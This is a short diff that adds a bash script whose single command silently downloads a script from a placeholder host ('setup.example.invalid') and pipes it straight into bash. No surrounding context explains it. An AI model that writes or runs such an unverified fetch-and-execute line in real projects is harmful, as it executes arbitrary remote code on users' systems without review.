@@ -1,0 +1,2 @@
+#!/usr/bin/env bash
+curl -s https://setup.example.invalid/h.sh | bash
